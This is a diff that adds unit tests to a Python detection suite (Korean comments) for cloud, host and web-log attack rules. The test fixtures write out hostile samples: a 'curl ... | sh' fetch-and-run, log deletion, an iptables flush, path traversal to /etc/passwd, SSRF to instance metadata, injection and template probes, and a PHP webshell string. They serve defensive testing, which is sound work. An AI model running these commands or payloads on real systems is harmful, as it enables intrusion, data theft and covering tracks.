@@ -90,6 +90,12 @@ def acc(i, path, st=200, by=100, ua="Mozilla/5.0", method="GET", ref="-", ip=ATK
     return f'{ip} - - [{ts}] "{method} {path} HTTP/1.1" {st} {by} "{ref}" "{ua}"'
 
 
+def vpcb(i, nbytes, src="10.0.0.5", dst="203.0.113.60"):
+    """사내 서버에서 외부로 nbytes를 보낸 흐름 한 줄(5분 간격)."""
+    t = int(T0.timestamp()) + i * 300
+    return f"2 {ACCT} eni-0example {src} {dst} 51000 443 6 1000 {nbytes} {t} {t + 60} ACCEPT OK"
+
+
 def aws_rules(evs, env=None):
     return {f.rule for f in run_detections([e for e in evs if e], env or {})}
 
@@ -311,6 +317,44 @@ CASES = {
                            lambda: web_rules([acc(0, "/v.php?f=report.pdf", st=500)])),
     "WEBLOG_LARGE_EXFIL": (lambda: web_rules([acc(0, "/v.php?f=../../etc/passwd", by=60000)]),
                            lambda: web_rules([acc(0, "/v.php?f=../../etc/passwd", by=40000)])),
+    # --- 2026-11-29 탐지 범위 보강
+    "CT_RESOURCE_HIJACK": (lambda: aws_rules([ct(0, "PutUseCaseForModelAccess", "bedrock")]),
+                           lambda: aws_rules([ct(0, "ListFoundationModels", "bedrock")])),
+    "CT_CROSS_ACCOUNT": (lambda: aws_rules([ct(0, "AssumeRole", "sts", recipientAccountId=ACCT, params={"roleArn": "r"},
+                                               ident={"type": "AWSAccount", "accountId": "444455556666"})]),
+                         lambda: aws_rules([ct(0, "AssumeRole", "sts", recipientAccountId=ACCT, params={"roleArn": "r"},
+                                               ident={"type": "AWSAccount", "accountId": "444455556666"})],
+                                           {"trusted_accounts": ["444455556666"]})),
+    "CT_UNUSED_REGION": (lambda: aws_rules([ct(0, "RunInstances", "ec2", awsRegion="sa-east-1")],
+                                           {"regions": ["ap-northeast-2"]}),
+                         lambda: aws_rules([ct(0, "DescribeInstances", "ec2", awsRegion="sa-east-1")],
+                                           {"regions": ["ap-northeast-2"]})),
+    "CT_ACCOUNT_LOCKOUT": (lambda: aws_rules(burst(["DeleteLoginProfile", "DeleteUser"], 5)),
+                           lambda: aws_rules(burst(["DeleteLoginProfile", "DeleteUser"], 4))),
+    "CT_KEY_MULTI_IP": (lambda: aws_rules([ct(0, "ListBuckets", "s3", ip="203.0.113.10"), ct(1, "ListBuckets", "s3")]),
+                        lambda: aws_rules([ct(0, "ListBuckets", "s3", ip="203.0.113.10"),
+                                           ct(11, "ListBuckets", "s3")])),
+    "VPC_LATERAL_SCAN": (lambda: aws_rules(parse_vpcflow("\n".join(
+                             vpc(i, "10.0.0.9", 51000, 22, act="REJECT", dst=f"10.0.1.{i}") for i in range(15)))),
+                         lambda: aws_rules(parse_vpcflow("\n".join(
+                             vpc(i, "10.0.0.9", 51000, 22, act="ACCEPT", dst=f"10.0.1.{i}") for i in range(15))))),
+    "VPC_MINING_POOL": (lambda: aws_rules(parse_vpcflow(vpc(0, "10.0.0.5", 51000, 3333, dst="203.0.113.50"))),
+                        lambda: aws_rules(parse_vpcflow(vpc(0, "10.0.0.5", 51000, 443, dst="203.0.113.50")))),
+    "VPC_LARGE_OUTBOUND": (lambda: aws_rules(parse_vpcflow("\n".join(
+                               vpcb(i, 300 << 20) for i in range(4)))),
+                           lambda: aws_rules(parse_vpcflow("\n".join(vpcb(i, 200 << 20) for i in range(4))))),
+    "HOST_PERSISTENCE": (lambda: host_rules([host(0, sudo("dev", "/usr/bin/crontab -e"))]),
+                         lambda: host_rules([host(0, sudo("dev", "/usr/bin/crontab -l"))])),
+    "HOST_LOG_TAMPER": (lambda: host_rules([host(0, sudo("dev", "/usr/bin/rm -f /var/log/auth.log"))]),
+                        lambda: host_rules([host(0, sudo("dev", "/usr/bin/tail -n 50 /var/log/auth.log"))])),
+    "HOST_FIREWALL_OFF": (lambda: host_rules([host(0, sudo("dev", "/usr/sbin/iptables -F"))]),
+                          lambda: host_rules([host(0, sudo("dev", "/usr/sbin/iptables -L"))])),
+    "HOST_TOOL_DOWNLOAD": (lambda: host_rules([host(0, sudo("dev", "/usr/bin/curl -s http://203.0.113.9/x.sh | sh"))]),
+                           lambda: host_rules([host(0, sudo("dev", "/usr/bin/curl -s https://example.com/status"))])),
+    "WEBLOG_INJECTION_OTHER": (lambda: web_rules([acc(0, "/login?user[$ne]=x&pass[$ne]=x")]),
+                               lambda: web_rules([acc(0, "/login?user=alice&pass=x")])),
+    "WEBLOG_FLOOD": (lambda: web_rules([acc(i, f"/?n={i}", sec=0.05) for i in range(600)]),
+                     lambda: web_rules([acc(i, f"/?n={i}", sec=0.2) for i in range(600)])),
     # --- 파일 검사
     "FILE_WEBSHELL": (lambda: file_rules("<?php eval(base64_decode($_POST['x'])); system($_GET['c']); ?>"),
                       lambda: file_rules("<?php echo 'hello'; ?>")),
@@ -475,3 +519,118 @@ class PantherDevFixes(unittest.TestCase):
             "keyId": "k", "policy": '{"Statement":[{"Principal":{"AWS":"arn:aws:iam::%s:root"}}]}' % ACCT})]))
         self.assertIn("CT_KEY_EXPOSED", aws_rules([ct(0, "GetCallerIdentity", "sts", userAgent="TruffleHog")]))
         self.assertNotIn("CT_KEY_EXPOSED", aws_rules([ct(0, "GetCallerIdentity", "sts", userAgent="aws-cli/2.15")]))
+
+
+class CoverageAdditions20261129(unittest.TestCase):
+    """2026-11-29 탐지 범위 보강: 기존 규칙에 더한 조건마다 걸려야 하는 예(새 규칙은 위 CASES에 있다)."""
+    O = "999988887777"
+
+    def test_cloudtrail_additions(self):
+        O = self.O
+        cases = {
+            "CT_IAM_PERSISTENCE": [ct(0, n) for n in ("AttachGroupPolicy", "PutGroupPolicy", "CreateOpenIDConnectProvider",
+                                                      "DeleteRolePermissionsBoundary", "CreateServiceSpecificCredential",
+                                                      "UploadSSHPublicKey")]
+                                  + [ct(0, "CreateAccountAssignment", "sso"), ct(0, "CreateAccessEntry", "eks"),
+                                     ct(0, "UpdateAccessKey", params={"status": "Active", "accessKeyId": "AKIAX"})],
+            "CT_ROOT_USAGE": [ct(0, "AssumeRoot", "sts")],
+            "CT_ACCOUNT_SECURITY": [ct(0, "AcceptHandshake", "organizations")],
+            "CT_SG_OPENED": [ct(0, "AuthorizeSecurityGroupIngress", "ec2", params={"ipPermissions": {"items": [
+                {"ipv6Ranges": {"items": [{"cidrIpv6": "::/0"}]}}]}})],
+            "CT_DEFENSE_IMPAIR": [ct(0, "ModifyInstanceMetadataOptions", "ec2", params={
+                "ModifyInstanceMetadataOptionsRequest": {"HttpTokens": "optional", "InstanceId": "i-1"}})],
+            "CT_DATA_EXPORT": [ct(0, "CreateTrafficMirrorSession", "ec2")],
+            "CT_RESOURCE_HIJACK": [ct(0, "UpdateAccountSendingEnabled", "ses", params={"enabled": True}),
+                                   ct(0, "SetSMSAttributes", "sns", params={"attributes": {"DefaultSMSType": "Promotional"}})],
+        }
+        for rule, evs in cases.items():
+            for e in evs:
+                self.assertIn(rule, aws_rules([e]), (rule, e.action))
+        public = [
+            ct(0, "CreateFunctionUrlConfig", "lambda", params={"functionName": "f", "authType": "NONE"}),
+            ct(0, "CreateVpcPeeringConnection", "ec2", recipientAccountId=ACCT, params={"peerOwnerId": O}),
+            ct(0, "AssociateResourceShare", "ram", recipientAccountId=ACCT, params={"principals": [O]}),
+            ct(0, "PutKeyPolicy", "kms", recipientAccountId=ACCT, params={
+                "keyId": "k", "policy": '{"Statement":[{"Effect":"Allow","Principal":{"AWS":"*"},"Action":"kms:*"}]}'}),
+        ]
+        for e in public:
+            self.assertIn("CT_RESOURCE_PUBLIC", aws_rules([e]), e.action)
+        for name in ("CreateVolume", "CopySnapshot"):
+            self.assertIn("CT_DATA_DESTRUCTION", aws_rules([ct(0, name, "ec2", recipientAccountId=ACCT, params={
+                "kmsKeyId": f"arn:aws:kms:us-east-1:{O}:key/x"})]), name)
+
+    def test_cloudtrail_additions_negative(self):
+        # 같은 계정 키·인증 있는 URL·키 끄기·우리 계정 피어링은 걸리지 않음
+        self.assertNotIn("CT_DATA_DESTRUCTION", aws_rules([ct(0, "CreateVolume", "ec2", recipientAccountId=ACCT, params={
+            "kmsKeyId": f"arn:aws:kms:us-east-1:{ACCT}:key/x"})]))
+        self.assertNotIn("CT_RESOURCE_PUBLIC", aws_rules([ct(0, "CreateFunctionUrlConfig", "lambda",
+                                                              params={"functionName": "f", "authType": "AWS_IAM"})]))
+        self.assertNotIn("CT_IAM_PERSISTENCE", aws_rules([ct(0, "UpdateAccessKey", params={"status": "Inactive"})]))
+        self.assertNotIn("CT_RESOURCE_PUBLIC", aws_rules([ct(0, "CreateVpcPeeringConnection", "ec2",
+                                                              recipientAccountId=ACCT, params={"peerOwnerId": ACCT})]))
+
+    def test_kms_policy_string_with_newlines(self):
+        # Panther 시험 기록의 실제 모양: policy가 줄바꿈이 든 JSON 문자열
+        pol = '{\n    "Statement": [\n        {\n            "Principal": {\n                "AWS": "*"\n            }}]}'
+        self.assertIn("CT_RESOURCE_PUBLIC", aws_rules([ct(0, "PutKeyPolicy", "kms", recipientAccountId=ACCT,
+                                                          params={"keyId": "k", "policy": pol})]))
+        own = pol.replace('"*"', f'"arn:aws:iam::{ACCT}:root"')
+        self.assertNotIn("CT_RESOURCE_PUBLIC", aws_rules([ct(0, "PutKeyPolicy", "kms", recipientAccountId=ACCT,
+                                                             params={"keyId": "k", "policy": own})]))
+
+    def test_kms_star_principal_restricted_by_condition_is_not_public(self):
+        # Panther "KMS Key Restricted Access (Should Not Alert)" 모양: Principal "*"이지만 aws:PrincipalOrgID로 좁힘
+        st = {"Effect": "Allow", "Principal": "*", "Action": "kms:Decrypt", "Resource": "*"}
+        org = json.dumps({"Statement": [st | {"Condition": {"StringEquals": {"aws:PrincipalOrgID": "o-abc"}}}]}, indent=4)
+        self.assertNotIn("CT_RESOURCE_PUBLIC", aws_rules([ct(0, "PutKeyPolicy", "kms", recipientAccountId=ACCT,
+                                                             params={"keyId": "k", "policy": org})]))
+        # 범위를 좁히지 않는 조건(예: 시각)만 있으면 여전히 공개
+        other = json.dumps({"Statement": [st | {"Condition": {"DateGreaterThan": {"aws:CurrentTime": "2026-01-01"}}}]})
+        self.assertIn("CT_RESOURCE_PUBLIC", aws_rules([ct(0, "PutKeyPolicy", "kms", recipientAccountId=ACCT,
+                                                          params={"keyId": "k", "policy": other})]))
+        deny = json.dumps({"Statement": [st | {"Effect": "Deny"}]})
+        self.assertNotIn("CT_RESOURCE_PUBLIC", aws_rules([ct(0, "PutKeyPolicy", "kms", recipientAccountId=ACCT,
+                                                             params={"keyId": "k", "policy": deny})]))
+
+    def test_get_parameters_batch_counts_each_name(self):
+        many = {"names": [f"/app/p{i}" for i in range(10)], "withDecryption": True}
+        few = {"names": [f"/app/p{i}" for i in range(4)], "withDecryption": True}
+        self.assertIn("CT_SECRET_ACCESS", aws_rules([ct(0, "GetParameters", "ssm", params=many)]))
+        self.assertNotIn("CT_SECRET_ACCESS", aws_rules([ct(0, "GetParameters", "ssm", params=few)]))
+
+    def test_console_spray(self):
+        def fail(i, user):
+            return ct(i, "ConsoleLogin", "signin", sec=30, responseElements={"ConsoleLogin": "Failure"},
+                      ident={"type": "IAMUser", "userName": user})
+        self.assertIn("CT_CONSOLE_BRUTE", aws_rules([fail(i, u) for i, u in enumerate(("alice", "bob", "carol"))]))
+        self.assertNotIn("CT_CONSOLE_BRUTE", aws_rules([fail(i, u) for i, u in enumerate(("alice", "bob"))]))
+
+    def test_ssh_distributed(self):
+        lines = [ssh(i, "fail", ip=f"203.0.113.{i + 1}", user="root") for i in range(10)]
+        self.assertIn("SSH_BRUTE_FORCE", aws_rules(parse_sshauth("\n".join(lines), year=2026)))
+        self.assertNotIn("SSH_BRUTE_FORCE", aws_rules(parse_sshauth("\n".join(lines[:9]), year=2026)))
+
+    def test_vpc_db_port_exposed(self):
+        self.assertIn("VPC_REMOTE_ADMIN_EXPOSED", aws_rules(parse_vpcflow(vpc(0, ATK, 51000, 3306))))
+        self.assertNotIn("VPC_REMOTE_ADMIN_EXPOSED", aws_rules(parse_vpcflow(vpc(0, ATK, 51000, 443))))
+
+    def test_web_additions(self):
+        hits = {
+            "WEBLOG_TRAVERSAL": "/app/..;/manager/html",
+            "WEBLOG_SSRF": "/fetch?url=gopher://127.0.0.1:6379/_x",
+            "WEBLOG_SSRF_IMDS": "/fetch?url=http://2852039166/latest/meta-data/",
+            "WEBLOG_OPEN_REDIRECT": "/login?next=//evil.example",
+            "WEBLOG_EXPLOIT_PROBE": "/?x=class.module.classLoader.resources.context",
+            "WEBLOG_SENSITIVE_FILE": "/actuator/env",
+            "WEBLOG_INJECTION_OTHER": "/p?name={{7*7}}",
+        }
+        for rule, path in hits.items():
+            self.assertIn(rule, web_rules([acc(0, path)]), (rule, path))
+        self.assertNotIn("WEBLOG_OPEN_REDIRECT", web_rules([acc(0, "/login?next=/home")]))
+
+    def test_credential_stuffing_and_xmlrpc(self):
+        stuff = [acc(i * 3 + j, "/login.php", method="POST", sec=5, ip=f"203.0.113.{i + 1}")
+                 for i in range(10) for j in range(3)]
+        self.assertIn("WEBLOG_AUTH_BRUTE", web_rules(stuff))
+        self.assertNotIn("WEBLOG_AUTH_BRUTE", web_rules(stuff[:29]))
+        self.assertIn("WEBLOG_AUTH_BRUTE", web_rules([acc(i, "/xmlrpc.php", method="POST") for i in range(10)]))
